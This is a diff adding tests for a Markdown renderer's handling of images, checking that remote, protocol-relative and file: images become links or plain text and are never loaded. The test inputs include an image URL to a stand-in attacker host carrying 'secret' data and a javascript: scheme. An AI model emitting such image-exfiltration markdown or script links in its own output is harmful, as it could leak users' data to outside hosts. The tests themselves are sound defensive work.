@@ -93,6 +93,58 @@ describe("MarkdownContent code blocks", () => {
   });
 });
 
+describe("MarkdownContent images", () => {
+  it("does not load a remote image, linking to it instead", () => {
+    const md = "![chart](https://attacker.example/?d=secret)";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(container.querySelector("img")).toBeNull();
+    const link = screen.getByTestId("markdown-image");
+    expect(link.tagName).toBe("A");
+    expect(link.textContent).toBe("chart");
+    expect(link.getAttribute("href")).toBe(
+      "https://attacker.example/?d=secret"
+    );
+    expect(link.getAttribute("target")).toBe("_blank");
+    expect(link.getAttribute("rel")).toBe("noopener noreferrer");
+  });
+
+  it("labels an image without alt text with its URL", () => {
+    const md = "![](https://example.com/pic.png)";
+    render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(screen.getByTestId("markdown-image").textContent).toBe(
+      "https://example.com/pic.png"
+    );
+  });
+
+  it("does not load protocol-relative or file: images", () => {
+    const md =
+      "![a](//attacker.example/a.png) ![b](file://attacker.example/share/b.png)";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(container.querySelector("img")).toBeNull();
+    expect(screen.getAllByTestId("markdown-image")).toHaveLength(2);
+  });
+
+  it("shows only the alt text for a scheme the sanitizer blanked", () => {
+    const md = "![evil](javascript:alert(1))";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(container.querySelector("img")).toBeNull();
+    const label = screen.getByTestId("markdown-image");
+    expect(label.tagName).toBe("SPAN");
+    expect(label.textContent).toBe("evil");
+  });
+
+  it("renders an image inside a link as text, not a nested anchor", () => {
+    const md = "[![build](https://img.example/badge.svg)](https://ci.example)";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(container.querySelector("img")).toBeNull();
+    expect(container.querySelectorAll("a")).toHaveLength(1);
+    expect(container.querySelector("a")!.getAttribute("href")).toBe(
+      "https://ci.example"
+    );
+    expect(screen.getByTestId("markdown-image").tagName).toBe("SPAN");
+  });
+});
+
 describe("MarkdownContent links", () => {
   it("keeps a file:// target so a host can open the file", () => {
     const md = "[report](file:///C:/Users/me/ai-tools-out/report.docx)";
